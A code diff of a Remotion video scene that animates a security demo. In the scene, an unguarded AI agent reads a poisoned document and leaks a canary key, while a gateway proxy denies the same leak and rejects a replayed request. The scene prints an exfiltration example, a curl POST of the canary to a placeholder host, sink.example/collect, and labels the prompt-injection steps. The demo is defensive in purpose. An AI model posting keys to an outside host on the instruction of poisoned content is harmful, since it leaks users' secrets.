@@ -6,14 +6,16 @@ import {
 	useCurrentFrame,
 	useVideoConfig,
 } from "remotion";
+import { AegisMark } from "../AegisLogo";
 import {
 	AegisIcons,
 	AnimatedCursor,
 	CameraRig,
+	ChapterChrome,
 	type CursorWaypoint,
 	CutTheCurve,
 	focusAttenuation,
-	HudOverlay,
+	GlitchBurst,
 	MorphPill,
 	type MorphPillShape,
 	MotionBlurGroup,
@@ -25,45 +27,20 @@ import { COLORS, EASINGS, FONTS, SCENES, SPRINGS } from "../theme";
 import { getSceneBeats } from "../voiceover-map";
 
 const PILL_CLEAN: MorphPillShape = {
-	width: 340,
-	height: 54,
+	width: 320,
+	height: 52,
 	borderRadius: 999,
 	backgroundColor: "rgba(16, 185, 129, 0.14)",
 	borderColor: COLORS.clean,
 };
 
 const PILL_TAINTED: MorphPillShape = {
-	width: 632,
-	height: 56,
+	width: 600,
+	height: 54,
 	borderRadius: 999,
 	backgroundColor: "rgba(245, 158, 11, 0.16)",
 	borderColor: COLORS.tainted,
 };
-
-interface TimelineStep {
-	readonly id: string;
-	readonly label: string;
-	readonly detail: string;
-	readonly offsetFromB1: number;
-	readonly color: string;
-}
-
-const LEFT_STEPS: readonly TimelineStep[] = [
-	{
-		id: "left-read",
-		label: "01 // TOOL CALL: read_workspace_doc",
-		detail: "Reads poisoned fixture + canary fake_id_ed25519",
-		offsetFromB1: 56,
-		color: COLORS.tainted,
-	},
-	{
-		id: "left-sink",
-		label: "02 // OUTBOUND SINK: http_post",
-		detail: "POST https://sink.example/collect { key: fake_id_ed25519 }",
-		offsetFromB1: 184,
-		color: COLORS.deny,
-	},
-] as const;
 
 export const Scene04SplitAttack: React.FC = () => {
 	const frame = useCurrentFrame();
@@ -72,32 +49,30 @@ export const Scene04SplitAttack: React.FC = () => {
 	const beats = getSceneBeats("splitAttack");
 	const [b1, b2, b3, b4] = beats;
 
-	// Dynamic beat anchor frames derived from voiceover-map.ts
 	const panStart = b2.localStartFrame;
 	const panEnd = panStart + 38;
-	const taintStart = b2.localStartFrame + 96;
-	const taintLockedFrame = b2.localStartFrame + 140;
-	const sinkHitFrame = b3.localStartFrame + 28;
+	const taintStart = b2.localStartFrame + 92;
+	const taintLockedFrame = b2.localStartFrame + 135;
+	const sinkHitFrame = b3.localStartFrame + 26;
 	const denyCardFrame = b3.localStartFrame + 80;
-	const approveBtnAppearFrame = b3.localStartFrame + 210;
+	const approveBtnAppearFrame = b3.localStartFrame + 200;
 	const cursorEnterFrame = b4.localStartFrame;
 	const cursorClickFrame = b4.localStartFrame + 60;
 	const nonceConsumedFrame = cursorClickFrame + 8;
-	const replayArriveStart = b4.localStartFrame + 168;
+	const replayArriveStart = b4.localStartFrame + 162;
 	const replayImpactFrame = b4.localStartFrame + 200;
-	const exfilBannerFrame = b1.localStartFrame + 320;
-	const curlPreviewFrame = b1.localStartFrame + 230;
+	const exfilBannerFrame = b1.localStartFrame + 280;
 
-	// Camera spotlight kinematics: settle Left (+130, 1.10) -> whip-pan Right (-130, 1.10)
+	// Spotlight camera pan: settle Left (+120, 1.09) -> whip-pan Right (-120, 1.09)
 	const evalCamX = (f: number): number => {
 		if (f < panStart) {
-			return interpolate(f, [0, 26], [0, 130], {
+			return interpolate(f, [0, 26], [0, 120], {
 				easing: EASINGS.snappyDecel,
 				extrapolateLeft: "clamp",
 				extrapolateRight: "clamp",
 			});
 		}
-		return interpolate(f, [panStart, panEnd], [130, -130], {
+		return interpolate(f, [panStart, panEnd], [120, -120], {
 			easing: EASINGS.whipPan,
 			extrapolateLeft: "clamp",
 			extrapolateRight: "clamp",
@@ -106,17 +81,16 @@ export const Scene04SplitAttack: React.FC = () => {
 
 	const evalCamScale = (f: number): number => {
 		if (f < panStart) {
-			return interpolate(f, [0, 26], [1.0, 1.1], {
+			return interpolate(f, [0, 26], [1.0, 1.09], {
 				easing: EASINGS.snappyDecel,
 				extrapolateLeft: "clamp",
 				extrapolateRight: "clamp",
 			});
 		}
-		// Subtle optical breath during whip-pan midpoint without losing 1.10x lock
 		return interpolate(
 			f,
 			[panStart, Math.round((panStart + panEnd) / 2), panEnd],
-			[1.1, 1.06, 1.1],
+			[1.09, 1.05, 1.09],
 			{
 				easing: EASINGS.snappyDecel,
 				extrapolateLeft: "clamp",
@@ -129,7 +103,6 @@ export const Scene04SplitAttack: React.FC = () => {
 	const camDx = evalCamX(frame) - evalCamX(frame - 1);
 	const camScale = evalCamScale(frame);
 
-	// Focus attenuation: Beat 1 focuses Left Pane; Beats 2-4 focus Right Pane
 	const leftDimProgress = interpolate(
 		frame,
 		[panStart, panStart + 28],
@@ -165,7 +138,6 @@ export const Scene04SplitAttack: React.FC = () => {
 			? focusAttenuation(true, 1)
 			: focusAttenuation(false, rightInitialDim * rightReturnFocus * 0.84);
 
-	// Pane initial entrances
 	const leftPaneSpring = spring({
 		frame: Math.max(0, frame - 8),
 		fps,
@@ -177,7 +149,27 @@ export const Scene04SplitAttack: React.FC = () => {
 		config: SPRINGS.crisp,
 	});
 
-	// Beat 1: Left pane EXFILTRATED crimson alert
+	// Beat 1: Left pane animated canary token flow (01 read -> 02 http_post -> EXFILTRATED)
+	const leftReadAppear = b1.localStartFrame + 48;
+	const leftTokenTravel = interpolate(
+		frame,
+		[b1.localStartFrame + 95, exfilBannerFrame - 12],
+		[0, 1],
+		{
+			easing: EASINGS.whipPan,
+			extrapolateLeft: "clamp",
+			extrapolateRight: "clamp",
+		},
+	);
+	const leftSinkAppear = b1.localStartFrame + 165;
+	const leakedBytes = Math.round(
+		interpolate(frame, [exfilBannerFrame - 20, exfilBannerFrame + 45], [0, 419], {
+			easing: EASINGS.snappyDecel,
+			extrapolateLeft: "clamp",
+			extrapolateRight: "clamp",
+		}),
+	);
+
 	const exfilSpring = spring({
 		frame: Math.max(0, frame - exfilBannerFrame),
 		fps,
@@ -198,18 +190,8 @@ export const Scene04SplitAttack: React.FC = () => {
 		extrapolateLeft: "clamp",
 		extrapolateRight: "clamp",
 	});
-	const leftAuditSweep = interpolate(
-		frame,
-		[b1.localStartFrame + 40, b1.localEndFrame],
-		[0, 100],
-		{
-			easing: EASINGS.snappyDecel,
-			extrapolateLeft: "clamp",
-			extrapolateRight: "clamp",
-		},
-	);
 
-	// Beat 2: MorphPill CLEAN -> TAINTED_EXTERNAL // MONOTONIC LOCK
+	// Beat 2: MorphPill CLEAN -> TAINTED_EXTERNAL
 	const taintProgress = interpolate(
 		frame,
 		[taintStart, taintLockedFrame],
@@ -231,58 +213,8 @@ export const Scene04SplitAttack: React.FC = () => {
 			extrapolateRight: "clamp",
 		},
 	);
-	const taintSealLineOpacity = interpolate(
-		frame,
-		[b2.localStartFrame + 230, b2.localStartFrame + 258],
-		[0, 1],
-		{
-			easing: EASINGS.snappyDecel,
-			extrapolateLeft: "clamp",
-			extrapolateRight: "clamp",
-		},
-	);
-	const jcsVerifyPct = interpolate(
-		frame,
-		[denyCardFrame + 40, approveBtnAppearFrame - 10],
-		[0, 100],
-		{
-			easing: EASINGS.snappyDecel,
-			extrapolateLeft: "clamp",
-			extrapolateRight: "clamp",
-		},
-	);
-	const queueReadySweep = interpolate(
-		frame,
-		[approveBtnAppearFrame + 30, b3.localEndFrame],
-		[0, 100],
-		{
-			easing: EASINGS.snappyDecel,
-			extrapolateLeft: "clamp",
-			extrapolateRight: "clamp",
-		},
-	);
-	const replayLedgerOpacity = interpolate(
-		frame,
-		[replayImpactFrame + 48, replayImpactFrame + 72],
-		[0, 1],
-		{
-			easing: EASINGS.snappyDecel,
-			extrapolateLeft: "clamp",
-			extrapolateRight: "clamp",
-		},
-	);
 
-	// Beat 3: Outbound sink -> DENY (-32003) card + [ Approve 1-Shot Nonce ] button
-	const sinkHitOpacity = interpolate(
-		frame,
-		[sinkHitFrame, sinkHitFrame + 16],
-		[0, 1],
-		{
-			easing: EASINGS.snappyDecel,
-			extrapolateLeft: "clamp",
-			extrapolateRight: "clamp",
-		},
-	);
+	// Beat 3: Outbound sink -> DENY (-32003) card + [ Approve 1-Shot Nonce ]
 	const denySpring = spring({
 		frame: Math.max(0, frame - denyCardFrame),
 		fps,
@@ -303,6 +235,16 @@ export const Scene04SplitAttack: React.FC = () => {
 		extrapolateLeft: "clamp",
 		extrapolateRight: "clamp",
 	});
+	const jcsVerifyPct = interpolate(
+		frame,
+		[denyCardFrame + 24, approveBtnAppearFrame - 10],
+		[0, 100],
+		{
+			easing: EASINGS.snappyDecel,
+			extrapolateLeft: "clamp",
+			extrapolateRight: "clamp",
+		},
+	);
 	const approveBtnSpring = spring({
 		frame: Math.max(0, frame - approveBtnAppearFrame),
 		fps,
@@ -319,7 +261,7 @@ export const Scene04SplitAttack: React.FC = () => {
 		},
 	);
 
-	// Beat 4: Cursor click squash + cyan ripple -> ALLOW x1 -> REPLAY bounce
+	// Beat 4: Cursor clicks [ Approve 1-Shot Nonce ] -> ALLOW x1 -> REPLAY REJECTED (NO clipping!)
 	const buttonPressScale =
 		frame >= cursorClickFrame && frame <= cursorClickFrame + 16
 			? interpolate(frame - cursorClickFrame, [0, 5, 16], [1, 0.91, 1], {
@@ -331,7 +273,7 @@ export const Scene04SplitAttack: React.FC = () => {
 	const clickRippleRadius = interpolate(
 		frame,
 		[cursorClickFrame, cursorClickFrame + 24],
-		[10, 96],
+		[10, 90],
 		{
 			easing: EASINGS.snappyDecel,
 			extrapolateLeft: "clamp",
@@ -365,7 +307,7 @@ export const Scene04SplitAttack: React.FC = () => {
 		},
 	);
 
-	// 2nd REPLAY request arrives at replayImpactFrame and bounces backward off crimson shield
+	// Constrained replay recoil (-26px -> -10px) inside padded wrapper so left edge NEVER clips!
 	const replayOpacity = interpolate(
 		frame,
 		[replayArriveStart, replayArriveStart + 12],
@@ -378,15 +320,15 @@ export const Scene04SplitAttack: React.FC = () => {
 	);
 	const replayOffsetX =
 		frame < replayImpactFrame
-			? interpolate(frame, [replayArriveStart, replayImpactFrame], [-160, 0], {
+			? interpolate(frame, [replayArriveStart, replayImpactFrame], [-52, 12], {
 					easing: EASINGS.snappyDecel,
 					extrapolateLeft: "clamp",
 					extrapolateRight: "clamp",
 				})
 			: interpolate(
 					frame,
-					[replayImpactFrame, replayImpactFrame + 16, replayImpactFrame + 46],
-					[0, -76, -54],
+					[replayImpactFrame, replayImpactFrame + 14, replayImpactFrame + 42],
+					[12, -22, -10],
 					{
 						easing: EASINGS.tactileOvershoot,
 						extrapolateLeft: "clamp",
@@ -397,8 +339,8 @@ export const Scene04SplitAttack: React.FC = () => {
 		frame >= replayImpactFrame
 			? interpolate(
 					frame,
-					[replayImpactFrame, replayImpactFrame + 14, replayImpactFrame + 44],
-					[0, -3.4, -1.6],
+					[replayImpactFrame, replayImpactFrame + 14, replayImpactFrame + 42],
+					[0, -1.5, -0.6],
 					{
 						easing: EASINGS.snappyDecel,
 						extrapolateLeft: "clamp",
@@ -421,12 +363,12 @@ export const Scene04SplitAttack: React.FC = () => {
 	const isNonceConsumed = frame >= nonceConsumedFrame;
 	const isReplayRejected = frame >= replayImpactFrame;
 
-	// Exact coordinates inside SplitStage (1920 x 800, Right Pane centered at x = 1407)
+	// Exact coordinates inside SplitStage CameraRig matching [ Approve 1-Shot Nonce ] button center
 	const cursorWaypoints: readonly CursorWaypoint[] = [
-		{ frame: cursorEnterFrame, x: 1620, y: 710 },
-		{ frame: cursorClickFrame - 10, x: 1407, y: 664 },
-		{ frame: cursorClickFrame, x: 1407, y: 664, click: true },
-		{ frame: cursorClickFrame + 54, x: 1560, y: 700 },
+		{ frame: cursorEnterFrame, x: 1620, y: 540 },
+		{ frame: cursorClickFrame - 10, x: 1415, y: 472 },
+		{ frame: cursorClickFrame, x: 1415, y: 472, click: true },
+		{ frame: cursorClickFrame + 34, x: 1510, y: 505 },
 	];
 
 	const rightAccent = isReplayRejected
@@ -438,16 +380,6 @@ export const Scene04SplitAttack: React.FC = () => {
 				: isTainted
 					? COLORS.tainted
 					: COLORS.clean;
-
-	const hudStatus = isReplayRejected
-		? "REPLAY // REJECTED_NONCE_CONSUMED"
-		: isNonceConsumed
-			? "NONCE // CONSUMED_ALLOW_X1"
-			: isDenied
-				? "GATE // DENY_-32003_ARG_HASH"
-				: isTainted
-					? "TAINT // TAINTED_EXTERNAL_LOCKED"
-					: "BASELINE // SYNTHETIC_REPRODUCTION";
 
 	return (
 		<StageFrame
@@ -461,30 +393,26 @@ export const Scene04SplitAttack: React.FC = () => {
 				enterDuration={20}
 				exitDuration={18}
 			>
-				<AbsoluteFill
-					style={{
-						display: "flex",
-						flexDirection: "column",
-					}}
-				>
-					{/* Crisp & Unblurred Top Header outside CameraRig & MotionBlurGroup */}
+				<AbsoluteFill style={{ display: "flex", flexDirection: "column" }}>
+					{/* Clean Editorial Header */}
 					<div
 						style={{
-							padding: "76px 96px 0",
+							padding: "68px 96px 16px",
 							display: "flex",
 							justifyContent: "space-between",
 							alignItems: "flex-end",
 							gap: 24,
+							borderBottom: `1px solid ${COLORS.border}`,
 							position: "relative",
 							zIndex: 20,
 						}}
 					>
-						<div style={{ display: "flex", flexDirection: "column", gap: 8 }}>
+						<div style={{ display: "flex", flexDirection: "column", gap: 6 }}>
 							<div
 								style={{
 									display: "flex",
 									alignItems: "center",
-									gap: 12,
+									gap: 10,
 									opacity: interpolate(frame, [4, 18], [0, 1], {
 										easing: EASINGS.snappyDecel,
 										extrapolateLeft: "clamp",
@@ -492,11 +420,11 @@ export const Scene04SplitAttack: React.FC = () => {
 									}),
 								}}
 							>
-								<AegisIcons.Shield size={22} color={COLORS.accent} />
+								<AegisMark size={22} color={COLORS.accent} />
 								<span
 									style={{
 										fontFamily: FONTS.mono,
-										fontSize: 20,
+										fontSize: 17,
 										fontWeight: 700,
 										letterSpacing: "0.06em",
 										color: COLORS.accent,
@@ -512,10 +440,10 @@ export const Scene04SplitAttack: React.FC = () => {
 								weight="heavy"
 								style={{
 									fontFamily: FONTS.display,
-									fontSize: 46,
+									fontSize: 44,
 									fontWeight: 700,
-									letterSpacing: "-0.02em",
-									lineHeight: 1.1,
+									letterSpacing: "-0.025em",
+									lineHeight: 1.08,
 									color: COLORS.text,
 								}}
 							/>
@@ -523,12 +451,8 @@ export const Scene04SplitAttack: React.FC = () => {
 
 						<div
 							style={{
-								padding: "10px 18px",
-								borderRadius: 12,
-								backgroundColor: COLORS.surfaceElevated,
-								border: `1px solid ${COLORS.border}`,
 								fontFamily: FONTS.mono,
-								fontSize: 20,
+								fontSize: 17,
 								color: COLORS.textMuted,
 								whiteSpace: "nowrap",
 							}}
@@ -537,14 +461,14 @@ export const Scene04SplitAttack: React.FC = () => {
 						</div>
 					</div>
 
-					{/* Split-Screen Spotlight Stage inside CameraRig + Horizontal MotionBlurGroup */}
+					{/* Split-Screen Spotlight Stage */}
 					<div
 						style={{
 							position: "relative",
 							flex: 1,
 							overflow: "hidden",
-							marginTop: 18,
-							marginBottom: 56,
+							marginTop: 12,
+							marginBottom: 24,
 						}}
 					>
 						<CameraRig x={camX} scale={camScale} transformOrigin="50% 50%">
@@ -558,11 +482,11 @@ export const Scene04SplitAttack: React.FC = () => {
 									style={{
 										width: "100%",
 										height: "100%",
-										padding: "56px 96px",
+										padding: "36px 96px",
 										boxSizing: "border-box",
 										display: "grid",
 										gridTemplateColumns: "1fr 4px 1fr",
-										gap: 28,
+										gap: 30,
 										alignItems: "stretch",
 									}}
 								>
@@ -576,186 +500,211 @@ export const Scene04SplitAttack: React.FC = () => {
 													extrapolateRight: "clamp",
 												}) * leftAtten.opacity,
 											filter: leftAtten.filter,
-											transform: `translateY(${interpolate(leftPaneSpring, [0, 1], [36, 0], { easing: EASINGS.snappyDecel, extrapolateLeft: "clamp", extrapolateRight: "clamp" }).toFixed(2)}px)`,
+											transform: `translateY(${interpolate(leftPaneSpring, [0, 1], [32, 0], { easing: EASINGS.snappyDecel, extrapolateLeft: "clamp", extrapolateRight: "clamp" }).toFixed(2)}px)`,
 											display: "flex",
 										}}
 									>
-										<SpecularCard
-											accentColor={COLORS.deny}
-											borderColor={
-												frame >= exfilBannerFrame
-													? `${COLORS.deny}AA`
-													: COLORS.border
-											}
-											padding={26}
-											sweepDelay={14}
-											style={{
-												flex: 1,
-												display: "flex",
-												flexDirection: "column",
-												justifyContent: "space-between",
-											}}
+										<GlitchBurst
+											triggerFrame={exfilBannerFrame}
+											duration={14}
+											intensity={6}
+											style={{ flex: 1, display: "flex" }}
 										>
-											<div>
-												<div
-													style={{
-														display: "flex",
-														justifyContent: "space-between",
-														alignItems: "center",
-														paddingBottom: 16,
-														marginBottom: 18,
-														borderBottom: `1px solid ${COLORS.border}`,
-													}}
-												>
-													<div>
-														<div
-															style={{
-																fontFamily: FONTS.mono,
-																fontSize: 18,
-																color: COLORS.deny,
-																fontWeight: 700,
-																letterSpacing: "0.06em",
-															}}
-														>
-															{"LEFT PANE // NO PROXY"}
-														</div>
-														<div
-															style={{
-																fontFamily: FONTS.display,
-																fontSize: 30,
-																fontWeight: 700,
-																color: COLORS.text,
-															}}
-														>
-															UNGUARDED BASELINE
-														</div>
-													</div>
-
+											<SpecularCard
+												accentColor={COLORS.deny}
+												borderColor={
+													frame >= exfilBannerFrame
+														? `${COLORS.deny}AA`
+														: COLORS.border
+												}
+												padding={28}
+												sweepDelay={14}
+												style={{
+													flex: 1,
+													display: "flex",
+													flexDirection: "column",
+													justifyContent: "space-between",
+												}}
+											>
+												<div>
 													<div
 														style={{
-															padding: "8px 16px",
-															borderRadius: 999,
-															backgroundColor: `${COLORS.deny}22`,
-															border: `1px solid ${COLORS.deny}`,
-															fontFamily: FONTS.mono,
-															fontSize: 18,
-															fontWeight: 700,
-															color: COLORS.deny,
-														}}
-													>
-														{frame >= exfilBannerFrame
-															? "COMPROMISED"
-															: "DIRECT STDIO"}
-													</div>
-												</div>
-
-												{/* Left Step Sequence */}
-												<div
-													style={{
-														display: "flex",
-														flexDirection: "column",
-														gap: 14,
-													}}
-												>
-													{LEFT_STEPS.map((step) => {
-														const appearAt =
-															b1.localStartFrame + step.offsetFromB1;
-														const stepSpring = spring({
-															frame: Math.max(0, frame - appearAt),
-															fps,
-															config: SPRINGS.crisp,
-														});
-														const stepOpacity = interpolate(
-															frame,
-															[appearAt, appearAt + 14],
-															[0, 1],
-															{
-																easing: EASINGS.snappyDecel,
-																extrapolateLeft: "clamp",
-																extrapolateRight: "clamp",
-															},
-														);
-														return (
-															<div
-																key={step.id}
-																style={{
-																	opacity: stepOpacity,
-																	transform: `translateY(${interpolate(stepSpring, [0, 1], [22, 0], { easing: EASINGS.snappyDecel, extrapolateLeft: "clamp", extrapolateRight: "clamp" }).toFixed(2)}px)`,
-																	padding: "14px 18px",
-																	borderRadius: 12,
-																	backgroundColor: COLORS.surfaceElevated,
-																	border: `1px solid ${step.color}66`,
-																	display: "flex",
-																	flexDirection: "column",
-																	gap: 6,
-																}}
-															>
-																<div
-																	style={{
-																		fontFamily: FONTS.mono,
-																		fontSize: 19,
-																		fontWeight: 700,
-																		color: step.color,
-																	}}
-																>
-																	{step.label}
-																</div>
-																<div
-																	style={{
-																		fontFamily: FONTS.mono,
-																		fontSize: 19,
-																		color: COLORS.text,
-																	}}
-																>
-																	{step.detail}
-																</div>
-															</div>
-														);
-													})}
-
-													{/* Canary Payload Preview */}
-													<div
-														style={{
-															opacity: interpolate(
-																frame,
-																[curlPreviewFrame, curlPreviewFrame + 22],
-																[0, 1],
-																{
-																	easing: EASINGS.snappyDecel,
-																	extrapolateLeft: "clamp",
-																	extrapolateRight: "clamp",
-																},
-															),
-															padding: "14px 18px",
-															borderRadius: 12,
-															backgroundColor: COLORS.ground,
-															border: `1px solid ${COLORS.border}`,
-															fontFamily: FONTS.mono,
-															fontSize: 18,
-															color: COLORS.textMuted,
-															lineHeight: 1.45,
+															display: "flex",
+															justifyContent: "space-between",
+															alignItems: "center",
+															paddingBottom: 16,
+															marginBottom: 20,
+															borderBottom: `1px solid ${COLORS.border}`,
 														}}
 													>
 														<div>
-															{"$ curl -X POST https://sink.example/collect"}
+															<div
+																style={{
+																	fontFamily: FONTS.mono,
+																	fontSize: 16,
+																	color: COLORS.deny,
+																	fontWeight: 700,
+																	letterSpacing: "0.06em",
+																}}
+															>
+																{"LEFT PANE // NO PROXY"}
+															</div>
+															<div
+																style={{
+																	fontFamily: FONTS.display,
+																	fontSize: 30,
+																	fontWeight: 700,
+																	color: COLORS.text,
+																}}
+															>
+																UNGUARDED BASELINE
+															</div>
 														</div>
-														<div style={{ color: COLORS.deny }}>
-															{
-																'  -d \'{"canary":"fake_id_ed25519"}\' -> 200 OK'
-															}
+
+														<div
+															style={{
+																padding: "7px 15px",
+																borderRadius: 999,
+																backgroundColor: `${COLORS.deny}22`,
+																border: `1px solid ${COLORS.deny}`,
+																fontFamily: FONTS.mono,
+																fontSize: 16,
+																fontWeight: 700,
+																color: COLORS.deny,
+															}}
+														>
+															{frame >= exfilBannerFrame
+																? "COMPROMISED"
+																: "DIRECT STDIO"}
+														</div>
+													</div>
+
+													{/* Animated Canary Flow Pipeline (Zero nested box clutter!) */}
+													<div
+														style={{
+															position: "relative",
+															display: "flex",
+															flexDirection: "column",
+															gap: 18,
+															paddingLeft: 18,
+															borderLeft: `2px solid ${COLORS.deny}44`,
+														}}
+													>
+														<div
+															style={{
+																opacity: interpolate(
+																	frame,
+																	[leftReadAppear, leftReadAppear + 14],
+																	[0, 1],
+																	{
+																		easing: EASINGS.snappyDecel,
+																		extrapolateLeft: "clamp",
+																		extrapolateRight: "clamp",
+																	},
+																),
+																padding: "14px 18px",
+																borderRadius: 12,
+																backgroundColor: COLORS.surfaceElevated,
+																borderLeft: `4px solid ${COLORS.tainted}`,
+															}}
+														>
+															<div
+																style={{
+																	fontFamily: FONTS.mono,
+																	fontSize: 17,
+																	fontWeight: 700,
+																	color: COLORS.tainted,
+																}}
+															>
+																01 // TOOL CALL: read_workspace_doc
+															</div>
+															<div
+																style={{
+																	fontFamily: FONTS.mono,
+																	fontSize: 18,
+																	color: COLORS.text,
+																	marginTop: 4,
+																}}
+															>
+																Reads poisoned fixture + canary fake_id_ed25519
+															</div>
+														</div>
+
+														{/* Animated Canary Token Packet Traveling Downward */}
+														<div
+															style={{
+																display: "flex",
+																alignItems: "center",
+																justifyContent: "space-between",
+																padding: "10px 16px",
+																borderRadius: 10,
+																backgroundColor: `${COLORS.deny}12`,
+																border: `1px dashed ${COLORS.deny}88`,
+																opacity: leftTokenTravel > 0.02 ? 1 : 0.25,
+																fontFamily: FONTS.mono,
+																fontSize: 16,
+															}}
+														>
+															<span style={{ color: COLORS.deny, fontWeight: 700 }}>
+																CANARY TOKEN IN FLIGHT →
+															</span>
+															<span
+																style={{
+																	padding: "4px 10px",
+																	borderRadius: 6,
+																	backgroundColor: COLORS.deny,
+																	color: "#FFFFFF",
+																	fontWeight: 700,
+																	transform: `translateX(${interpolate(leftTokenTravel, [0, 1], [-110, 0], { easing: EASINGS.snappyDecel, extrapolateLeft: "clamp", extrapolateRight: "clamp" }).toFixed(1)}px)`,
+																}}
+															>
+																fake_id_ed25519
+															</span>
+														</div>
+
+														<div
+															style={{
+																opacity: interpolate(
+																	frame,
+																	[leftSinkAppear, leftSinkAppear + 14],
+																	[0, 1],
+																	{
+																		easing: EASINGS.snappyDecel,
+																		extrapolateLeft: "clamp",
+																		extrapolateRight: "clamp",
+																	},
+																),
+																padding: "14px 18px",
+																borderRadius: 12,
+																backgroundColor: COLORS.surfaceElevated,
+																borderLeft: `4px solid ${COLORS.deny}`,
+															}}
+														>
+															<div
+																style={{
+																	fontFamily: FONTS.mono,
+																	fontSize: 17,
+																	fontWeight: 700,
+																	color: COLORS.deny,
+																}}
+															>
+																02 // OUTBOUND SINK: http_post
+															</div>
+															<div
+																style={{
+																	fontFamily: FONTS.mono,
+																	fontSize: 17,
+																	color: COLORS.text,
+																	marginTop: 4,
+																}}
+															>
+																POST https://sink.example/collect → 200 OK
+															</div>
 														</div>
 													</div>
 												</div>
-											</div>
 
-											{/* Beat 1: EXFILTRATED Banner + Continuous Leak Meter */}
-											<div
-												style={{
-													display: "flex",
-													flexDirection: "column",
-													gap: 12,
-												}}
-											>
+												{/* Clean Aligned EXFILTRATED Banner + Leaked Byte Counter (NO floating disconnected line!) */}
 												<div
 													style={{
 														opacity: exfilOpacity,
@@ -767,58 +716,61 @@ export const Scene04SplitAttack: React.FC = () => {
 														boxShadow: `0 0 42px -8px ${COLORS.denyGlow}`,
 														display: "flex",
 														alignItems: "center",
+														justifyContent: "space-between",
 														gap: 16,
-													}}
-												>
-													<AegisIcons.AlertTriangle
-														size={36}
-														color={COLORS.deny}
-													/>
-													<div>
-														<div
-															style={{
-																fontFamily: FONTS.display,
-																fontSize: 32,
-																fontWeight: 800,
-																letterSpacing: "0.03em",
-																color: COLORS.deny,
-																lineHeight: 1.1,
-															}}
-														>
-															EXFILTRATED
-														</div>
-														<div
-															style={{
-																fontFamily: FONTS.mono,
-																fontSize: 18,
-																color: COLORS.text,
-																marginTop: 4,
-															}}
-														>
-															Canary fake_id_ed25519 leaked without gate
-														</div>
-													</div>
-												</div>
-
-												<div
-													style={{
-														height: 6,
-														borderRadius: 999,
-														backgroundColor: COLORS.ground,
-														overflow: "hidden",
-														border: `1px solid ${COLORS.border}`,
 													}}
 												>
 													<div
 														style={{
-															width: `${leftAuditSweep.toFixed(1)}%`,
-															height: "100%",
-															backgroundColor: COLORS.deny,
+															display: "flex",
+															alignItems: "center",
+															gap: 14,
 														}}
-													/>
+													>
+														<AegisIcons.AlertTriangle
+															size={34}
+															color={COLORS.deny}
+														/>
+														<div>
+															<div
+																style={{
+																	fontFamily: FONTS.display,
+																	fontSize: 30,
+																	fontWeight: 800,
+																	letterSpacing: "0.03em",
+																	color: COLORS.deny,
+																	lineHeight: 1.1,
+																}}
+															>
+																EXFILTRATED
+															</div>
+															<div
+																style={{
+																	fontFamily: FONTS.mono,
+																	fontSize: 16,
+																	color: COLORS.text,
+																	marginTop: 4,
+																}}
+															>
+																Canary leaked without gate
+															</div>
+														</div>
+													</div>
+
+													<div
+														style={{
+															fontFamily: FONTS.mono,
+															fontSize: 24,
+															fontWeight: 800,
+															color: COLORS.deny,
+															...FONTS.tabularNums,
+														}}
+													>
+														{leakedBytes} B
+													</div>
 												</div>
-											</div>
-										</SpecularCard>
+											</SpecularCard>
+										</GlitchBurst>
 									</div>
 
 									{/* CRISP CENTER DIVIDER */}
@@ -840,14 +792,14 @@ export const Scene04SplitAttack: React.FC = () => {
 													extrapolateRight: "clamp",
 												}) * rightAtten.opacity,
 											filter: rightAtten.filter,
-											transform: `translateY(${interpolate(rightPaneSpring, [0, 1], [36, 0], { easing: EASINGS.snappyDecel, extrapolateLeft: "clamp", extrapolateRight: "clamp" }).toFixed(2)}px)`,
+											transform: `translateY(${interpolate(rightPaneSpring, [0, 1], [32, 0], { easing: EASINGS.snappyDecel, extrapolateLeft: "clamp", extrapolateRight: "clamp" }).toFixed(2)}px)`,
 											display: "flex",
 										}}
 									>
 										<SpecularCard
 											accentColor={rightAccent}
 											borderColor={`${rightAccent}99`}
-											padding={26}
+											padding={28}
 											sweepDelay={panStart + 18}
 											style={{
 												flex: 1,
@@ -870,7 +822,7 @@ export const Scene04SplitAttack: React.FC = () => {
 													<div
 														style={{
 															fontFamily: FONTS.mono,
-															fontSize: 18,
+															fontSize: 16,
 															color: COLORS.accent,
 															fontWeight: 700,
 															letterSpacing: "0.06em",
@@ -892,12 +844,12 @@ export const Scene04SplitAttack: React.FC = () => {
 
 												<div
 													style={{
-														padding: "8px 16px",
+														padding: "7px 15px",
 														borderRadius: 999,
 														backgroundColor: `${rightAccent}20`,
 														border: `1px solid ${rightAccent}`,
 														fontFamily: FONTS.mono,
-														fontSize: 18,
+														fontSize: 16,
 														fontWeight: 700,
 														color: rightAccent,
 													}}
@@ -921,14 +873,14 @@ export const Scene04SplitAttack: React.FC = () => {
 													flexDirection: "column",
 													alignItems: "center",
 													gap: 10,
-													marginTop: 14,
+													marginTop: 12,
 												}}
 											>
 												<MorphPill
 													from={PILL_CLEAN}
 													to={PILL_TAINTED}
 													progress={taintProgress}
-													style={{ padding: "0 20px" }}
+													style={{ padding: "0 18px" }}
 												>
 													<div
 														style={{
@@ -936,7 +888,7 @@ export const Scene04SplitAttack: React.FC = () => {
 															alignItems: "center",
 															gap: 10,
 															fontFamily: FONTS.mono,
-															fontSize: 20,
+															fontSize: 18,
 															fontWeight: 700,
 															color: isTainted ? COLORS.tainted : COLORS.clean,
 															whiteSpace: "nowrap",
@@ -944,12 +896,12 @@ export const Scene04SplitAttack: React.FC = () => {
 													>
 														{isTainted ? (
 															<AegisIcons.Lock
-																size={20}
+																size={18}
 																color={COLORS.tainted}
 															/>
 														) : (
 															<AegisIcons.CheckCircle
-																size={20}
+																size={18}
 																color={COLORS.clean}
 															/>
 														)}
@@ -961,7 +913,6 @@ export const Scene04SplitAttack: React.FC = () => {
 													</div>
 												</MorphPill>
 
-												{/* Monotonic Taint Bar */}
 												<div
 													style={{
 														width: "100%",
@@ -969,7 +920,7 @@ export const Scene04SplitAttack: React.FC = () => {
 														alignItems: "center",
 														gap: 12,
 														fontFamily: FONTS.mono,
-														fontSize: 16,
+														fontSize: 15,
 														color: COLORS.textMuted,
 													}}
 												>
@@ -980,7 +931,6 @@ export const Scene04SplitAttack: React.FC = () => {
 															height: 6,
 															borderRadius: 999,
 															backgroundColor: COLORS.ground,
-															border: `1px solid ${COLORS.border}`,
 															overflow: "hidden",
 														}}
 													>
@@ -1000,30 +950,29 @@ export const Scene04SplitAttack: React.FC = () => {
 															fontWeight: 700,
 														}}
 													>
-														{isTainted ? "NO DOWNGRADE" : "CLEAN"}
